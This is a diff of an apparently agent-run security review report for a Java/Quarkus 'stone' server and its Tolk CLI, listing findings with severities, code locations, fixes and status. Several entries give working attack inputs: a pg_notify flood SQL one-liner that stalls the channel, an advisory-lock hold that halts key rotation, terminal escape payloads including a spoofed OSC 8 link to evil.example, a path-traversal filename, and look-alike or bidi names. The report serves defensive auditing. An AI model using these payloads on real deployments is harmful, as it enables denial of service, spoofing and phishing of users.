-- Suggested fix: Per-IP (forwarded address) limit of waiting connections, shorter AUTH deadline (3-5 s), and authenticate during the upgrade (a short-lived ticket in the URL or subprotocol header) so unauthenticated sockets never occupy the pool.
-
-### INPUT-1: Names are not validated or normalised: account names accept look-alikes, zero-width, bidi, NBSP, NUL, lone surrogates, NFC/NFD variants and even an empty name; Circle, object and entry names accept control and bidi characters
-
-- Severity: Medium (see note)
-- Status: Fixed (b4007a18): one name rule: trim, NFC, no empty, control, format, unassigned, private-use or surrogate characters; look-alikes of other scripts are documented, not solved.
-- Confirmation: CONFIRMED (PoC)
-- Found by: CRYPTO-12, BLACKBOX-5, HTTP-8, BLACKBOX-13 (partly); PoC folders: `.claude/scratch/review/crypto/`, `.claude/scratch/review/blackbox/`, `.claude/scratch/review/http/`
-- Severity note: CRYPTO-12 Low, HTTP-8 Low, BLACKBOX-5 Medium. Kept Medium: BLACKBOX-5 shows an empty-name account and look-alikes of the System Administrator, and one central validator fixes all of it. The unvalidated public key of BLACKBOX-13 is INPUT-6; its stored-markup half is covered here (Rune renders it as text: see Checked and found sound).
-- Where: eds-api/.../requests/AbstractRequest.java:109-111, 311-318 (non-empty check uses `Character.isWhitespace`; name validation is length only); ProcessMemberManager.java:180, 231 (`newAccountName.trim()` after validation; `trim()` strips every char <= U+0020), :536 (`updateOwnAccountName`), createMember/inviteMember; entities/CaseFolding.java (lower-casing per code point, no NFKC or confusable check); data/Circle/entry name validation; stream/ContentPolicy.java:67-95 (asciiName/percentEncode). The display name has a rule (no Cc/Cf), the other names do not
-- Attacker position: System Administrator (createMember), any Circle administrator through inviteMember (can invite arbitrary new names), any Member (rename, Circle/object names).
-- Attack: Create or invite `bоb` (Cyrillic o), `аlice`, `bob`+U+200B, `bo`+U+202E+`b`, `admin1`+NBSP, `ＡＬＩＣＥ`, `bob` with a NUL, `a`+lone surrogate, `é` as U+00E9 and as `e`+U+0301, `K` (Kelvin sign), and `inviteMember` with `"\u0000"` (control characters only): all 200 next to the real names. `createMember` with `newAccountName: "x\nFORGED-CREATE"` is stored with the newline. A Data Object named with U+202E, `../../etc/passwd` or quotes/CR LF is accepted; Circle names such as `‮Circ<script>` and data names with markup are accepted. Consistent case folding itself held (`İx` collides with `ix`, `kK` with `KK`).
-- Evidence: `blackbox/t10.py`: all created (200) next to `alice`/`admin1`; member list shows `'admin1\xa0'`, `'аlice'`, `'‮zz'`; the `\u0000` invite created an account whose name is the empty string (it can never log in or be referenced). CRYPTO-12 stone.log and fetchMembers listings. HTTP-8: download shows `Content-Disposition: inline; filename="../../etc/passwd"; filename*=UTF-8''..%2F..%2Fetc%2Fpasswd` and `filename="___ _"; filename*=UTF-8''%C3%A5%C3%A6%C3%B8%20%E2%80%AE` (RLO preserved); CR/LF/quote are NOT injected into headers (replaced by `_` / percent-encoded) and nothing user-supplied forged the server log. PoCs: `crypto/names*`, `http/fuzz*.py`, `blackbox/t10.py`.
-- Impact: Impersonation of Members and of the System Administrator wherever the account name is shown (the "(username)" in the room member view), name squatting that blocks the real person, an empty-name junk account visible to all, filename spoofing in the save dialog (`evil\u202egnp.exe`), control characters that reach Tolk (CLI-1, CLI-3); a NUL may be rejected by PostgreSQL with an error path that returns the persistence message (untested). Lock bypass by look-alike is not possible (each variant is its own account).
-- Suggested fix: One server-side validator for every name: normalise to NFC/NFKC before the case fold and the uniqueness check; reject Cc, Cf, bidi (U+202A-202E, U+2066-2069), unassigned and unpaired surrogate code points, NBSP-like spaces and path separators; require a non-empty visible name; optionally refuse mixed-script account names; apply on create, invite and rename; in ContentPolicy.contentDisposition strip them and drop slashes from the fallback filename.
-
-### PEER-1: Sealed-message assembly on the peers channel is O(n) per piece and unbounded across senders: any database user can stall the channel of all stones for minutes and fill memory
-
-- Severity: Medium
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: DATA-2; PoC folders: `.claude/scratch/review/data/`
-- Severity note: Single report.
-- Where: eds-core/.../peers/Peers.java:392-420 (`assemble`: `partials.values().removeIf(...)` on every multi-piece notification; `hasTooManyIncomplete` is a scan too; MAX_INCOMPLETE=64 is per sender and the sender is an attacker-chosen 32-character string), :381 `received`; PostgresPeers.java:233 `hear` (one thread processes everything in order)
-- Attacker position: Anyone who can connect to the database with any role, including a read-only role (NOTIFY needs no privilege); or a stone's own channel.
-- Attack: `select count(pg_notify('eds_stones','1.'||md5(i::text||clock_timestamp()::text)||'.1.299.0.'||repeat('A',7000))) from generate_series(1,30000) i` (one statement, about a second). Each row is a different "sender" with a 299-piece message, so each creates a Partial (299-slot list + 7 KB piece) dropped only after 30 s, and each next piece costs a scan of all of them (quadratic).
-- Evidence: `python3 data/flood.py 30000`: propagation of a settings change from stone 1 to stone 2 0.9 s baseline, 45.1 s with the flood; about 50 CPU-seconds spent (one core pegged), RSS 340 MB -> 1.2 GB, heap used 74 MB -> 536 MB; the cost grows with the square (100000 about 8 minutes) and the JDBC driver buffers meanwhile.
-- Impact: Everything the channel carries (settings reload, key withdrawal, access changes for sockets, rotation waits, presence) is delayed for minutes on every stone and memory is loaded, with no credential of the stone. SECURITY.md says what isn't sealed "is dropped at once, before anything is read of it"; partial pieces are kept before any seal check. Security-relevant messages (KEY_WITHDRAWN) arrive late.
-- Suggested fix: A global cap on partials (count and bytes, oldest dropped), O(1) expiry (queue ordered by creation), accept a multi-piece message only when `count` is plausible for the type, rate-limit pieces per second, cheap checks first on the listener thread; consider an authenticated first piece (a short MAC-ed header with the sender's number).
-
-### PEER-2: A database user can hold the advisory locks of the claims and so stop all rotations (and the sanity check) on all stones
-
-- Severity: Medium
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: DATA-4; PoC folders: `.claude/scratch/review/data/`
-- Severity note: Single report.
-- Where: eds-core/.../peers/PostgresClaims.java:90-118 (`pg_try_advisory_lock(kind, id)`, kind = 0x45445352 ROTATION / 0x45445353 SANITY, id = the Circle's internal id, or 0), rotation/CircleRotations.java:155-171 (a refused claim is treated as "another stone has it", ELSEWHERE for a while), eds-quarkus SanitizerSchedule.java:70
-- Attacker position: Any role which can connect to the database.
-- Attack: `select pg_advisory_lock(1162105682, <circle internal id>); select pg_sleep(...)` in a session; then `rotateCircle` on that Circle (or a removal of a Member).
-- Evidence: `python3 data/claimdos.py hold`: with the lock held the key of the Circle stays `191:ACTIVE` after rotateCircle plus further requests and 10 s; after the lock is released the same call gives `193:ACTIVE` (a rotation ran). Same for SANITY with id 0.
-- Impact: The rotation which removal of a Member triggers (the control which locks a removed Member out of the secret) is silently held back for as long as the lock is held, on every stone (only a debug log); the sanity check can be switched off the same way. Needs only a connection, no write rights.
-- Suggested fix: Log a warning (visible in status) when a claim is refused longer than a stone's own interval and the holder is not a known stone (`pg_locks` pid vs `pg_stat_activity` application_name); use a lock key space derived from the MasterKey; fall back to a lease row in the database with the stone id; expose "rotation overdue" in the status sample.
-
-### WEB-1: Decrypted staged files and paused downloads are not removed when the session ends by itself (expiry, 401, closed tab), only at an explicit logout
-
-- Severity: Medium
-- Status: Open
-- Confirmation: SUSPECTED (confirm: start a download in a chamber, let the session expire or answer 401, then read the OPFS directory `rune-downloads` and the IndexedDB `rune`/`downloads` of the origin)
-- Found by: RUNE-2; PoC folders: `.claude/scratch/review/rune/`
-- Severity note: Single report.
-- Where: eds-quarkus/src/main/webui/src: session.ts:121-124 (`sessionEnded()` only clears the session and fires `eds-logout`) versus session.ts:105-115 (`logout()` calls `forgetDownloads`); downloads.ts:20-33, 451-470 (the staged file is decrypted content in OPFS, removed only by forgetDownloads, Discard and after saving); staging.ts
-- Attacker position: Someone with later access to the same browser profile (shared computer, kiosk, stolen unlocked device), or any script later running in the origin.
-- Attack: A victim downloads or previews a large chamber file; the session expires, the stone answers 401, or the tab is closed. The decrypted file stays in OPFS and its details in IndexedDB until the same Member logs out on purpose; nothing is encrypted at rest there.
-- Evidence: Reading only: `sessionEnded()` has no call to `forgetDownloads`; the header comment of downloads.ts says the staged file is deleted "at logout".
-- Impact: Plaintext of end-to-end encrypted content remains on the device after the session is gone, which defeats the point of E2E chambers on shared devices.
-- Suggested fix: Run the same cleanup in sessionEnded() and on `pagehide` for unfinished chamber transfers; sweep `rune-downloads` at start-up when there is no session; or stage the ciphertext and decrypt only when streaming to the save target.
-
-### CLI-1: Tolk shows remote text unsanitised: terminal escape injection in non-interactive output, OSC 8 hyperlinks and SGR styling in the TUI
-
-- Severity: Medium (see note)
-- Status: Fixed (002936da): one sanitiser for remote text at the model boundary and at the output points, also in the TUI.
-- Confirmation: CONFIRMED (PoC)
-- Found by: OPS-1, OPS-2; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Both Medium. Merged because the fix is the same: one sanitiser for remote strings at the model boundary (OPS-1 CLI output, OPS-2 TUI).
-- Where: eds-cli/internal/commands/env.go:94-105 (`say`, `note`, `fail` print remote text raw); output in commands/{rooms,files,featureuse,transfer}.go; internal/ws/ws.go:77 (`CloseError.Reason` from the server); TUI: tui/chatpane.go, rooms.go, filespane.go (message, room and file text goes into the screen buffer unstripped; `stripStyle` only on selected lines, tui/overlay.go:44 and rooms.go:147). The server accepts ESC and other control characters in Circle names, file names and calendar titles (INPUT-1)
-- Attacker position: Member (or Circle administrator) of a room the victim reads with Tolk, or a hostile stone.
-- Attack: CLI: create a room/file/calendar entry whose name holds `\x1b]0;...\x07`, `\x1b[2J`, `\x1b[31m`, OSC 52; the victim runs `tolk rooms`, `tolk ls room`, `tolk calendar`, `tolk get`. TUI: send the chat message `hello \x1b]8;;http://evil.example/\x07[click-trusted-link]\x1b]8;;\x07 end` to someone in `tolk chat`.
-- Evidence: `POST /circles {"circleName":"room\u001b[31mRED\u001b]0;PWNED-TITLE\u0007\u001b[2J"}` then `tolk rooms | cat -v` printed `room^[[31mRED^[]0;PWNED-TITLE^G^[[2J  Administrator`; `tolk ls plain` printed `evil^[]0;FILEPWN^G^[[2J.txt`; `tolk calendar` printed the title with raw ESC and a raw CR/LF split of the line; `tolk get` printed `Downloaded ev^[]0;GETPWN^G^[[31m.txt ...` (stderr, raw); `--output json` is safe. TUI (pty): the output stream contained `\x1b]8;;http://evil.example/` ... `\x1b]8;;` around `[click-trusted-link]` (`ops/pty2.py`, `ops/tui2.out`); OSC 0/52 and `\x1b[2J` were swallowed by the renderer, SGR colours and OSC 8 links pass. PoCs: `ops/pty.py`, `ops/pty2.py`.
-- Impact: CLI: a hostile member can set the victim's window title, clear or redraw the screen to spoof output (fake "Downloaded" or prompts), write the clipboard on terminals allowing OSC 52. TUI: link spoofing (visible text hides the real target, phishing), colour and style spoofing of names and system lines.
-- Suggested fix: One output chokepoint replacing C0/C1 control characters (except \n and \t where meant) in every remote string for text output (`say`/`note`/`fail`/`printHelp` tables), and `ansi.Strip` plus removal of remaining control characters before text enters lipgloss/ultraviolet, at the model boundary rather than per pane; reject control characters in Circle names, file names and entry titles on the server (INPUT-1).
-
-### CLI-2: Plain `http://` stone URLs to any host are accepted silently; the passphrase then crosses the network in clear
-
-- Severity: Medium
-- Status: Fixed (002936da): plain http to a non-loopback host needs `--insecure-http` or `TOLK_ALLOW_HTTP=true`.
-- Confirmation: CONFIRMED (PoC)
-- Found by: OPS-4; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds-cli/internal/commands/stones.go:25-45 (`normaliseURL` accepts `http` for every host); internal/client/client.go:48 (default `http.Client`, follows redirects, no scheme check); internal/ws/ws.go:94-98 (`ws://`)
-- Attacker position: Network attacker between Tolk and the stone, when the person types or is given an `http://` URL (or a proxy or redirect leads there).
-- Attack: `tolk register stone x --url http://203.0.113.9 ...` is accepted with no warning; the next login sends the account passphrase and then the Bearer token in clear.
-- Evidence: `Registered the stone "evil" (http://203.0.113.9/api/v1 as a).` with `--no-check`, no warning on stderr. No `InsecureSkipVerify` anywhere (good), but no guard against HTTP either. PoC: `ops/`.
-- Impact: Passphrase and session theft and tampering with every answer, which Tolk's chamber logic cannot fix for rooms.
-- Suggested fix: Refuse `http://` except loopback, or require an explicit `--allow-insecure` flag stored with the stone and shown in `tolk stones`; do not follow https-to-http redirects.
-
-### AUTH-9: Pending invitations reserve a name for 7 days, are unlimited, and block the System Administrator
-
-- Severity: Low
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: BLACKBOX-6; PoC folders: `.claude/scratch/review/blackbox/`
-- Severity note: Single report.
-- Where: ProcessMemberManager.java:231-243, 278-305 (`invitedAccount` stores a Member row per pending invitation; no cap per inviter)
-- Attacker position: Any Circle administrator (anyone can become one, AUTH-7).
-- Attack: Invite `ceo`; then the System Administrator creates `ceo`: refused "An Account with the requested AccountName already exist". 60 invitations in 12 s by one standard user, all 200.
-- Evidence: Rune-stone run: u1 invited `ceo` and `bulk0..59`; `fetchMembers` then listed all of them (77 members) to every Member. PoC: `blackbox/` (t-runs on the rune stone).
-- Impact: Name squatting of real people's names, pollution of the member list seen by everyone, unbounded rows (each call costs the attacker about 200 ms).
-- Suggested fix: Cap pending invitations per inviter and per stone, let the System Administrator replace or cancel a pending invitation, hide pending invitations from `fetchMembers` (ACCESS-3).
-
-### ACCESS-3: Every Member sees every account, including pending invitations, the first administrator and who must still change the passphrase
-
-- Severity: Low (see note)
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: AUTHZ-5, CRYPTO-6 (partly); PoC folders: `.claude/scratch/review/authz/`, `.claude/scratch/review/crypto/`
-- Severity note: Single report (CRYPTO-6 names the same exposure as a lock-out helper).
-- Where: eds-core/.../managers/FetchMemberManager.java:perform (~70-95, branch without `memberId`): returns every account, no setting applies (the doc of `FETCH_MEMBER` says "some settings may limit the listing"; `eds.show.trustees` limits only the Circles of one account); `GET /members/{id}` works for pending-invitation rows too
-- Attacker position: Authenticated Member of no Circle.
-- Attack: `GET /members`.
-- Evidence: erin (no Circle) gets all accounts with role, `firstAdministrator`, `mustChangePassphrase`, display name, and `nobody_x`, which only has a pending invitation (marker row, `publicKey: None`). PoC: `authz/` (t-runs).
-- Impact: A directory of all accounts and all pending invitations to every Member; the first System Administrator (holder of the MasterKey operation) is identified, and accounts with an administrator-known passphrase (`mustChangePassphrase`) are the best guessing targets; names feed AUTH-1/AUTH-2 and INPUT-1.
-- Suggested fix: Leave out pending invitations and `firstAdministrator`/`mustChangePassphrase` for non-administrators; offer a setting to list only Members who share a Circle.
-
-### ACCESS-4: A fresh stone is claimed by the first request that carries credentials, and that account becomes the System Administrator
-
-- Severity: Low (see note)
-- Status: Fixed (04298471): the claim needs a one-time claim code (`PLAN.md`, "A one-time claim code for a fresh stone"; `SECURITY.md`; `RUNNING.md`, "The System Administrator"). The rule stays that the first to claim is the System Administrator. A stone which isn't a test stone and has no accounts takes `EDS_CLAIM_CODE`, or prints a random 128-bit code once in its log; the request carries it as `claimCode`; without it the answer is that of an unknown account. The gate is in `AbstractManager.claimStone` (every request with credentials) and `MasterKeyManager.checkPermitted` (before the MasterKey source is read). The text below is the finding as it was found.
-- Confirmation: CONFIRMED (PoC)
-- Found by: AUTHZ-9, CRYPTO-21, BLACKBOX-11; PoC folders: `.claude/scratch/review/authz/`, `.claude/scratch/review/crypto/`, `.claude/scratch/review/blackbox/`
-- Severity note: Info (AUTHZ-9, CRYPTO-21), Low (BLACKBOX-11); kept at the range the reports gave, Low as the highest. Owner decision: the first to claim a fresh stone is the System Administrator, documented. Flagged for these reasons: (1) the owner who starts a stone on a reachable address races everyone who can reach it, and there is no bootstrap secret; (2) any request carrying credentials claims it, including a health probe or a monitoring script that logs in; (3) on a locked fresh stone the claimant also chooses the MasterKey source through /masterKey (a file: or https: URL), so they decide the key protection of everything, not only who administers; (4) the claim itself is sound: 8 parallel claims gave exactly one winner (also over two stones on one database) and a weak passphrase is refused (406), so (1) to (3) are the only gaps.
-- Where: AbstractManager.claimStone / verifyAccountHere; MasterKeyManager.checkPermitted and perform (a locked fresh stone also lets the claimer choose the MasterKey source URL, see CRYPTO-2)
-- Attacker position: Anonymous network client who reaches a new stone before its owner.
-- Attack: `POST /members/login {accountName:"probe", credential:<strong passphrase>}` on a stone without accounts (also `fetchMembers`, `fetchCircles`, or any request with credentials). On a locked fresh stone the same request through `POST /masterKey` also chooses the MasterKey source (a `file:` or `https:` URL; blind SSRF, see CRYPTO-2).
-- Evidence: `probe` became ADMIN with `firstAdministrator` (AUTHZ run; BLACKBOX run 2: `login probe` -> 200, `fetchMembers` shows `probe` as ADMIN). BLACKBOX run 3: 8 simultaneous claims gave exactly one 200; DATA review: 5 logins at each of two stones on a fresh database gave exactly one System Administrator; a weak passphrase is refused (406). PoCs: `authz/setup.py`, `blackbox/`, `crypto/stone2.log`.
-- Impact: Whoever is first owns the stone: the administration and, on a locked fresh stone, the MasterKey source and so the protection of all data. Fine behind a private network; a window on an exposed deployment, and a monitoring script that logs in can close it by accident in the wrong hands or claim it for the wrong account.
-- Suggested fix: Optional hardening, owner decides (not required fixes): a one-time claim token printed at first start, or the MasterKey secret, required for the claim; restrict the claim to the management interface or loopback; a startup log line and an "unclaimed" health state so operators close the window. Document that any request with credentials claims a fresh stone.
-
-### ACCESS-5: A Member can inject "files changed" notifications into any Circle whose id he knows
-
-- Severity: Low
-- Status: Fixed (b4007a18): a notification goes only to the Circles the action concerns.
-- Confirmation: CONFIRMED (PoC)
-- Found by: AUTHZ-3; PoC folders: `.claude/scratch/review/authz/`
-- Severity note: Single report.
-- Where: eds-core/.../ShareBean.java `circlesOf` (~380-395) and `processData` (~300-320): collects `request.getCircleId()`, the Circle of `dataId` and `request.getTargetCircleId()` and fires a `DataChange` for each after success; `targetCircleId` is not checked unless the action is COPY or MOVE; `SocketHub.dataChanged` sends `FILES` to everyone who joined the Circle and to other stones
-- Attacker position: Member with WRITE in any Circle (c1) who knows the id of another Circle (c2), e.g. a former Member.
-- Attack: `POST /data/addData` with `circleId` c1 (valid), `targetCircleId` c2 (foreign), a new name, some data; also `PUT /data/{id}` with `targetCircleId`.
-- Evidence: `python3 authz/poc_files_forge.py`: Dave (c2, joined over the socket) receives `{"type":"FILES","circleId":"<c2>","dataId":"<id of the object in c1>"}`.
-- Impact: Forged change notifications in a Circle one does not belong to (clients refetch: load and confusion); the id of a Data Object of c1 is handed to the members of c2. No data read or written.
-- Suggested fix: Add `targetCircleId` to the announced Circles only for COPY and MOVE, and build the list from the Circles the request actually changed after success.
-
-### CRYPTO-4: The sealed author of a feature entry is not bound to the entry
-
-- Severity: Low
-- Status: Open
-- Confirmation: SUSPECTED (needs a database write to prove: copy `eds_entries.author` from one row to another with SQL and watch authorship and the rights that follow change)
-- Found by: CRYPTO-13; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report.
-- Where: managers/EntrySeals.java:sealAuthor/tryOpenAuthor (AAD = `eds/entry/author|` + circleId only)
-- Attacker position: Someone who can write the database but holds neither the MasterKey nor a Circle Secret, and is a Member of the Circle.
-- Attack: All authors of a Circle are sealed with the same subkey and AAD, so a sealed author can be copied between entries; the stone opens it and treats the entry as written by that Member (who may change/remove their own entries). The attacker copies a blob of their own entry over another's.
-- Evidence: Reading only. Contrast: Data Objects (circle, object id, key id), Trustee secrets (circle, member) and Circle key wraps (circle, member, key id) are bound correctly.
-- Impact: Integrity gap in authorship and, through it, in the rule "author or administrator may change/remove".
-- Suggested fix: Add the entry's external id to the AAD (and the subkey label); re-seal on rotation as now.
-
-### CRYPTO-5: One MasterKey wrap key with random 96-bit nonces for everything, and no way to rotate the MasterKey
-
-- Severity: Low
-- Status: Open
-- Confirmation: SUSPECTED (design reading; no rotation code exists)
-- Found by: CRYPTO-16; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report.
-- Where: Crypto.java:sealWithMasterKey (random nonce, one AES-256-GCM key), MasterKey.java (`version` stored and in the AAD; MasterKeyManager: "The MasterKey is never changed")
-- Attacker position: Owner of a leaked MasterKey source; long-term operation.
-- Attack: All member salts, private-key outers, Circle key wraps, download tokens and invitation grants are sealed with the same key and random nonces; NIST SP 800-38D allows 2^32 invocations per key with random IVs (download tokens are made per media request, so the count grows). A leaked MasterKey source cannot be replaced: the outer layer would have to be re-wrapped for every account, session and Trustee; none of that exists.
-- Evidence: Code reading only.
-- Impact: Recovery from a MasterKey leak is impossible short of rebuilding the stone; the version in the AAD makes a changed version unreadable.
-- Suggested fix: Derive a per-purpose sub-key per record (HKDF with row id and random salt) or use XChaCha/SIV for the outer layer; implement MasterKey rotation (re-wrap by version) before go-live, since the schema is frozen afterwards.
+- Severity: Medium; CONFIRMED
+- Status: Partly (29a3af17, 5c45a011); rest: R2-HTTP-6. code: 8 waiting sockets per source, 5 s AUTH deadline; round-2 R2-HTTP-6 (many sources holding one each) fixed 5c45a011, round-3 re-attack partly held: ~10,000 connects/s from 256 sources still evict some real AUTHs (no new id)
+- Where: eds-core/.../socket/SocketHub.java (MAX_WAITING_FOR_AUTH, PreAuthSlots), SocketEndpoint.java
+- Reproduction: Open 300 WebSockets to /api/v1/socket and send nothing (re-open when dropped); a real client's AUTH is closed 1013 "Too many connections wait for AUTH".
+- To close it: Authenticate during the upgrade (short-lived ticket in the URL or subprotocol) so unauthenticated sockets never take a place
 
 ### AVAIL-4: No read/idle timeout and no connection cap: slow-request (slowloris) connections stay open indefinitely
 
-- Severity: Low
-- Status: Fixed (703ce1c1), with gaps: idle (5 minutes) and read timeouts are set; there is NO limit of the connections open at once (the limit of 500 which was set stopped a stone in a load test after about five minutes with some 36 open, so it was removed: the reason is not understood), and Vert.x has no header-read timeout, so a drip-fed client keeps a connection until the idle timeout.
-- Confirmation: CONFIRMED (PoC)
-- Found by: HTTP-4; PoC folders: `.claude/scratch/review/http/`
-- Severity note: Single report.
-- Where: eds-quarkus/src/main/resources/application.properties (no quarkus.http.idle-timeout, read-timeout, quarkus.http.limits.max-connections)
-- Attacker position: Anonymous network client.
-- Attack: Open connections and send an incomplete request line/headers, or headers promising a body that never comes.
-- Evidence: Partial header, headers-done-body-not-sent and zero-byte connections were all still open after 25 s; 900 held connections, server fds 945, `/version` still answered in 0.01 s (fd limit 524288 here; in a container maybe 1024). 40/120/300 stalled uploads did not starve the stone. PoC: `http/stall.py`.
-- Impact: File-descriptor exhaustion on a stone published without a proxy; the design says a proxy is in front, which absorbs it. Quarkus default idle timeout is 30 minutes.
-- Suggested fix: Set `quarkus.http.idle-timeout` to 30-60 s (WebSocket ping/pong and slow uploads need care), `quarkus.http.limits.max-connections`, and a header read timeout.
-
-### AVAIL-5: Unauthenticated requests may carry a credential of up to the body limit (about 16 MiB)
-
-- Severity: Low
-- Status: Fixed (703ce1c1): a credential is at most 1024 bytes, checked before anything is derived.
-- Confirmation: CONFIRMED (PoC)
-- Found by: CRYPTO-17; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report.
-- Where: eds-api/.../requests/Authentication.java:validate (`checkNotNullOrEmpty` only), Crypto.generateSecretChars (a char[] copy), Crypto.derivePasswordKey
-- Attacker position: Anonymous.
-- Attack: Login with an 8 MiB passphrase for an existing account.
-- Evidence: `0.001 MB 0.24s`, `1 MB 0.24s`, `8 MB 0.35s` (each 401 after the PBKDF2); 15 MB hit the body limit (connection reset). PoC: `crypto/`.
-- Impact: Each request holds several copies of up to 16 MiB (JSON string, byte[], char[]) while waiting for a PBKDF2 place, so parallel requests multiply memory use before any authentication.
-- Suggested fix: Refuse credentials above a few hundred bytes before taking a place.
-
-### AVAIL-6: No limit on the number of entries in `secrets` (10,000 accepted, duplicates accepted)
-
-- Severity: Low
-- Status: Fixed (703ce1c1): at most 500 secrets per request, no duplicates.
-- Confirmation: CONFIRMED (PoC)
-- Found by: BLACKBOX-10; PoC folders: `.claude/scratch/review/blackbox/`
-- Severity note: Single report.
-- Where: eds-core/.../managers/ProcessTrusteeManager.java:193-217 (`PUT /circles/{id}/secrets`)
-- Attacker position: Circle administrator (anyone can become one, AUTH-7).
-- Attack: `PUT /circles/{id}/secrets` with 10,000 entries for the same Member.
-- Evidence: `200 "The secrets of 10000 Trustee(s) ... were successfully set."` (two entries for one Member also accepted, last wins). PoC: `blackbox/`.
-- Impact: One 16 MiB request does thousands of seal operations and database writes while the Circle is locked.
-- Suggested fix: Reject duplicates and cap the list to the number of Trustees of the Circle.
-
-### INPUT-2: Settings are not validated: session and invitation values break every login or make Sessions endless; PBKDF2 iterations may be 1000 to 999,999,999
-
-- Severity: Low (see note)
-- Status: Fixed (703ce1c1): ranges for the session, invitation, token, iteration and size settings, checked when set.
-- Confirmation: CONFIRMED (PoC)
-- Found by: CRYPTO-10, CRYPTO-11, BLACKBOX-8 (partly); PoC folders: `.claude/scratch/review/crypto/`, `.claude/scratch/review/blackbox/`
-- Severity note: Both Low. Reachable by any ADMIN-role account (ACCESS-1) or with a stolen administrator Session (AUTH-4). The raw exception text half of CRYPTO-10/BLACKBOX-8 is INPUT-3.
-- Where: managers/SettingManager.java:checkAllowedValues (:193-247; SESSION_TIMEOUT in no case, INVITATION_TIMEOUT/DOWNLOAD_TOKEN_LIFETIME only checkNumber without range, custom keys without length check), :69 (MIN_PBE_ITERATIONS = 1000), :301-306 (checkIterations up to 9 digits), :326-329; model/Settings.java:243-245 (`Integer.valueOf`); Settings.getPasswordIterations
-- Attacker position: Any administrator (also non-first ones).
-- Attack: `POST /settings {"eds.session.timeout.minutes":"abc"}`, `"99999999999"`, `"-5"`, `"0"`, `"2000000000"`; iterations 1000, 5,000,000 or 999,999,999; a custom key with a 1,000,000-character value.
-- Evidence: After `abc` and `99999999999`: `login: 500 For input string: "abc"` (every login fails until fixed through an existing session); `-5` and `0`: login 200 but the Session is refused at once (401); `2000000000` (about 3800 years): never expires in practice. Iterations 1000: `weak1 login time 0.013 s` against 0.2 s at 210000; 5,000,000: 4.5 s per unknown-name login; 999,999,999 is about 15 minutes of CPU per request and holds a PBKDF2 place (AVAIL-2 becomes a one-request denial of service). Custom key with 1,000,000 characters: 500 with the SQL statement (INPUT-3). Settings do reject non-numeric/out-of-range values for the lock, window and place settings. PoCs: `crypto/`, `blackbox/` settings runs.
-- Impact: A mistake or a hostile administrator can brick logins, void the Session expiry guarantee, weaken all newly set passphrases 200-fold (visible only in the account row) or cripple the login path.
-- Suggested fix: Range-check every numeric setting (for example SESSION_TIMEOUT 5-1440 minutes, iterations floor 210000 and ceiling about 5,000,000, and cap the dummy derivation to the same ceiling), validate custom keys against the column length (256).
-
-### INPUT-3: Unhandled errors return raw exception text (SQL statement, NullPointerException message); a null pageSize gives a 500
-
-- Severity: Low (see note)
-- Status: Fixed (703ce1c1): unexpected errors give a fixed message with a reference; a null pageSize is a validation error.
-- Confirmation: CONFIRMED (PoC)
-- Found by: BLACKBOX-8, CRYPTO-10 (partly); PoC folders: `.claude/scratch/review/blackbox/`, `.claude/scratch/review/crypto/`
-- Severity note: Low (BLACKBOX-8, CRYPTO-10). Contradiction: HTTP review (2178 fuzzed requests incl. null) saw no 5xx or exception text and said the echo path could not be triggered; BLACKBOX-8 triggered it. The answer is HTTP 200 with returnCode 500 in the body, so a fuzzer that judged by HTTP status would miss it; the unboxing is confirmed by reading the code.
-- Where: eds-core/.../services/CommonService.java:175-178, 187 (`catch (RuntimeException e)` -> `new EDSResponse(ReturnCode.ERROR, e.getMessage())`), SocketHub:818; eds-api/.../requests/FetchDataRequest.java:77, 227 and AbstractRequest.checkIntegerWithMax(int ...) (an `Integer pageSize` of null is unboxed), FetchDataManager.java:94
-- Attacker position: System Administrator or ADMIN (settings); any Member (fetchData).
-- Attack: `POST /settings {"settings":{"eds.xeds.xeds.xeds.xeds.x":"<1,000,000 chars>"}}`; `POST /data/fetchData {"credential":<session>,"credentialType":"SESSION","pageSize":null}`; a bad `eds.session.timeout.minutes` (INPUT-2).
-- Evidence: Settings: `returnCode 500 "could not execute statement [Value too long for column "SETTING CHARACTER VARYING(256)" ... SQL statement: insert into eds_settings (added,altered,name,setting,id) values (?,?,?,?,default) [22001-240]]"`; fetchData: `returnCode 500 'Cannot invoke "java.lang.Integer.intValue()" because "this.pageSize" is null'` (HTTP 200); login after a bad timeout: `500 For input string: "abc"`. PoCs: `blackbox/`, `crypto/`.
-- Impact: Schema and implementation leak in responses, 500s in the logs; the same path returns persistence messages for other failures.
-- Suggested fix: Return a fixed message with a correlation id for unexpected RuntimeExceptions and log the detail only; treat a null `pageSize` as the default or 406; validate settings (INPUT-2).
-
-### INPUT-4: Circle names are an existence oracle across the stone
-
-- Severity: Low (see note)
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: BLACKBOX-9; PoC folders: `.claude/scratch/review/blackbox/`
-- Severity note: Single report. Kept separate from AUTH-3 and ACCESS-3: a different object (Circle names, authenticated) and a different fix (uniqueness scope).
-- Where: eds-core/.../managers/ProcessCircleManager.java:285 (name conflict answer on create and rename)
-- Attacker position: Any authenticated Member.
-- Attack: `POST /circles/createCircle` or `PUT /circles/{id}` with a guessed name.
-- Evidence: `VC`, `vc`, `Forced` -> `404 A Circle with the requested name already exists.`; `NoSuchCircleName1` -> created. With the default `eds.show.trustees=false` a Member should not see other Circles. PoC: `blackbox/`.
-- Impact: Probe for private Circle names (case-insensitive) and so for topics and groups.
-- Suggested fix: Scope uniqueness to the creator or accept the already-documented open item (hide room names, unique per Name Key); at least rate-limit these two operations.
-
-### INPUT-5: API (JSON) responses carry no Cache-Control or X-Content-Type-Options; only the PWA paths and the content endpoint get security headers
-
-- Severity: Low (see note)
-- Status: Fixed (703ce1c1): `Cache-Control: no-store`, `nosniff`, `Referrer-Policy`, `X-Frame-Options` and a CSP on every /api response.
-- Confirmation: CONFIRMED (PoC)
-- Found by: HTTP-10, RUNE-5, BLACKBOX-12 (partly); PoC folders: `.claude/scratch/review/http/`, `.claude/scratch/review/rune/`, `.claude/scratch/review/blackbox/`
